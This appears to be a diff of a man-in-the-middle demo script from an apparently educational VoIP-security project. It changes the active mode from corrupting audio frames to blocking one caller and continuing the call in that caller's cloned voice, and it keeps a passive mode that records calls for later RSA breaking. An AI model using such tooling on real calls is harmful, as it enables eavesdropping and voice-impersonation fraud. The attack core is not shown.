@@ -10,10 +10,11 @@
 # so it only has to be trusted once.
 #
 # Two modes:
-#   python mitm.py <receiver_B_ip>          PASSIVE: relay + record the whole call.
-#   python mitm.py <receiver_B_ip> flip     ACTIVE : corrupt each frame (no HMAC, so
-#                                                    B can't detect it - it just plays
-#                                                    garbage).
+#   python mitm.py <receiver_B_ip>                    PASSIVE: relay + record the whole
+#                                                     call (static now; break RSA later).
+#   python mitm.py <receiver_B_ip> takeover [clip.wav] ACTIVE: block A and continue the
+#                                                     call with B in A's cloned voice
+#                                                     (clip.wav, default fake.wav).
 #
 # Stop with Ctrl+C.
 
@@ -21,23 +22,25 @@ import sys
 
 import config
 from mitm_core import MitmProxy
+from audio import load_wav
 
 
 def main():
     if len(sys.argv) < 2:
         print("Usage:")
-        print("   python mitm.py <receiver_B_ip>          (passive: capture + relay)")
-        print("   python mitm.py <receiver_B_ip> flip     (active: bit-flip attack)")
+        print("   python mitm.py <receiver_B_ip>                     (passive: capture + relay)")
+        print("   python mitm.py <receiver_B_ip> takeover [clip.wav] (active: block A, speak as A)")
         print("")
         print("   For the full attack with a GUI + ARP spoofing: python hacker_app.py")
         sys.exit(1)
 
     receiver_B_ip = sys.argv[1]
-    attack_mode = (len(sys.argv) >= 3 and sys.argv[2] == "flip")
+    attack_mode = (len(sys.argv) >= 3 and sys.argv[2] == "takeover")
+    clip_path = sys.argv[3] if len(sys.argv) >= 4 else None
 
     print("=" * 62)
     print("  MITM proxy (Laptop C / Eve)  -  command line")
-    print("  Mode   : " + ("ACTIVE - corrupt the live audio" if attack_mode else "PASSIVE capture + relay"))
+    print("  Mode   : " + ("ACTIVE - block A, continue the call as A" if attack_mode else "PASSIVE capture + relay"))
     print("  Forward: A  ->  this laptop  ->  B (" + receiver_B_ip + ")")
     print("=" * 62)
 
@@ -49,6 +52,7 @@ def main():
         on_capture=lambda kind, data, desc, noise_path=None:
             print("  [" + kind + "] " + str(len(data)) + " bytes  " + data[:48].hex(" ") + " ..."),
         get_attack_mode=lambda: attack_mode,
+        get_clone_audio=(lambda: load_wav(clip_path)) if clip_path else None,
     )
 
     try:
